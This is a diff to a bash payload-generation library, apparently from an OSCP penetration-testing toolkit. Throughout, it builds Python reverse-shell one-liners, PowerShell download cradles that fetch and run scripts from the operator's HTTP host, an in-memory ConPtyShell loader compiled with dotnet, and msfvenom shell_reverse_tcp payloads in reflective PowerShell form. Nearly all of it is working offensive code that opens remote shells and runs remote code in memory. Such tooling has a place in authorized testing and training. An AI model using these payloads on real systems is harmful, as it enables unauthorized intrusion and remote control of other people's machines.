@@ -6,6 +6,8 @@ source $SCRIPTDIR/general.sh
 source $SCRIPTDIR/network.sh
 # shellcheck source=~/oscp/scripts/common/encoding_utils.sh
 source $SCRIPTDIR/encoding_utils.sh
+# shellcheck source=~/oscp/scripts/common/reverse_shell_shellcode.sh
+source $SCRIPTDIR/reverse_shell_shellcode.sh
 
 prepare_generic_linux_shell() {
     if [ -z "$host_port" ]; then
@@ -53,6 +55,8 @@ get_perl_reverse_shell() {
 get_python_reverse_shell() {
     prepare_generic_linux_shell
     local reverse_shell='import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("'$host_ip'",'$host_port'));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.Popen(["'$default_shell'", "-i"], preexec_fn=os.setsid);'
+    #local reverse_shell="import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"$host_ip\",'$host_port'));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty; pty.spawn(\"$default_shell\")"
+    #local reverse_shell="import socket,os;s=socket.socket();s.connect((\"$host_ip\",'$host_port'));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty;pty.spawn(\"$default_shell\")"
     local python_exe=""
     if [[ -z $python_version ]]; then
         #assume it is 3.5 - 3.10
@@ -274,7 +278,11 @@ get_powershell_interactive_shell() {
     local stty_cols=$(echo "$stty_size" | awk '{print $2}')
     sed -i -E 's/\{stty_rows\}/"'$stty_rows'";/g' $shell_file_name
     sed -i -E 's/\{stty_cols\}/"'$stty_cols'";/g' $shell_file_name    
-    reverse_shell=$(cat $SCRIPTDIR/../ps1/reverse_interactive_shell_stub.ps1 | sed -E 's/\$\{http_ip\}/'$http_ip'/g' | sed -E 's/\$\{http_port\}/'$http_port'/g' | sed -E 's/\$\{filename\}/'$shell_file_name'/g')
+    if [[ -z $reverse_shell_option ]] || [[ $reverse_shell_option == *"cradle"* ]]; then
+        reverse_shell=$(generate_iwr_cradle "$shell_file_name")
+    elif [[ $reverse_shell_option == *"download"* ]]; then
+        reverse_shell=$(cat $SCRIPTDIR/../ps1/reverse_interactive_shell_stub.ps1 | sed -E 's/\$\{http_ip\}/'$http_ip'/g' | sed -E 's/\$\{http_port\}/'$http_port'/g' | sed -E 's/\$\{filename\}/'$shell_file_name'/g')
+    fi
     if [[ ! -z "$powershell_additional_commands" ]]; then
         reverse_shell=$(echo "$reverse_shell" | sed -E 's/\$\{additional_commands\}/'$powershell_additional_commands'/g')
     fi
@@ -291,22 +299,32 @@ get_powershell_interactive_shell() {
 
 }
 
+prepare_conpty() {
+    local target_file=$1
+    if [[ -z $target_file ]]; then
+        echo "Target file must be specified for prepare_conpty."
+        return 1
+    fi
+    stty_size=$(stty size)
+    stty_rows=$(echo "$stty_size" | awk '{print $1}')
+    stty_cols=$(echo "$stty_size" | awk '{print $2}')
+    sed -E -i 's/\{host_ip\}/'"$host_ip"'/g' $target_file
+    sed -E -i 's/\{host_port\}/'"$host_port"'/g' $target_file
+    sed -E -i 's/\{stty_rows\}/'"$stty_rows"'/g' $target_file
+    sed -E -i 's/\{stty_cols\}/'"$stty_cols"'/g' $target_file
+}
+
 # special, do not do cmd=$(get_powershell_interactive_shell)
 # because this function outputs too much unnecessary text
 # use the cmd that is set after running this function instead
 get_powershell_interactive_shell_compiled() {
     prepare_generic_windows_shell
     cp -rf $SCRIPTDIR/../cs/ConPtyShell .
-    stty_size=$(stty size)
-    stty_rows=$(echo "$stty_size" | awk '{print $1}')
-    stty_cols=$(echo "$stty_size" | awk '{print $2}')
-    sed -E -i 's/\{host_ip\}/'"$host_ip"'/g' ConPtyShell/ConPtyShell.cs
-    sed -E -i 's/\{host_port\}/'"$host_port"'/g' ConPtyShell/ConPtyShell.cs
-    sed -E -i 's/\{stty_rows\}/'"$stty_rows"'/g' ConPtyShell/ConPtyShell.cs
-    sed -E -i 's/\{stty_cols\}/'"$stty_cols"'/g' ConPtyShell/ConPtyShell.cs
+
     if [[ -z $dotnet_command ]]; then
         dotnet_command="csc"
     fi
+    prepare_conpty "ConPtyShell/ConPtyShell.cs"
     build_dotnet "ConPtyShell"
     if [[ ! -f ConPtyShell.done ]]; then
         unzip -qq -o build.zip 
@@ -348,6 +366,31 @@ get_powershell_interactive_shell_reflected() {
     cmd+=". .\\Reflect.ps1;"
     cmd+="Invoke-Reflect $host_ip $host_port $stty_rows $stty_cols;"
 
+}
+
+get_powershell_interactive_shell_memory() {
+    
+    dotnet_command="build"
+    prepare_generic_windows_shell
+    cp -rf $SCRIPTDIR/../cs/ConPtyShell .
+    prepare_conpty "ConPtyShell/ConPtyShell.cs"
+    if [[ -z $dotnet_command ]]; then
+        dotnet_command="build"
+    fi
+    build_dotnet "ConPtyShell"
+    if [[ ! -f ConPtyShell.done ]]; then
+        echo "Compilation failed. Please check the build logs."
+        return 1
+    fi
+    unzip -qq -o build.zip
+    cp $SCRIPTDIR/../ps1/reverse_shell_in_memory.ps1 .
+    sed -i -E 's/\{http_ip\}/'"$http_ip"'/g' reverse_shell_in_memory.ps1
+    sed -i -E 's/\{http_port\}/'"$http_port"'/g' reverse_shell_in_memory.ps1
+    sed -i -E "s/\{payload_file\}/$target_build_dir\/$output_file/g" reverse_shell_in_memory.ps1
+    sed -i -E "s/\{payload_class\}/ConPtyShellMainClass/g" reverse_shell_in_memory.ps1
+    sed -i -E "s/\{payload_method\}/ConPtyShellMain/g" reverse_shell_in_memory.ps1
+    generate_iwr_cradle "reverse_shell_in_memory.ps1"
+    
 }
 
 get_windows_binaries_powershell() {
@@ -456,7 +499,10 @@ get_powershell_in_memory_shell() {
     if [[ -z $host_ip ]]; then
         host_ip=$(get_host_ip)
     fi
-    msfvenom -p windows/x64/shell_reverse_tcp LHOST=$host_ip LPORT=$host_port -f psh-reflection -o payload.ps1 >> $trail_log
+    if [[ -z $payload_type ]]; then
+        payload_type="windows/x64/shell_reverse_tcp"
+    fi
+    msfvenom -p $payload_type LHOST=$host_ip LPORT=$host_port -f psh-reflection -o payload.ps1 >> $trail_log
     cp $SCRIPTDIR/../ps1/reverse_shell_in_memory.ps1 .
     cat payload.ps1 >> reverse_shell_in_memory.ps1
     rm payload.ps1
@@ -512,7 +558,6 @@ create_nim_reverse_shell() {
         echo "$cmd"
     fi
 }
-
 
 
 start_listener() {
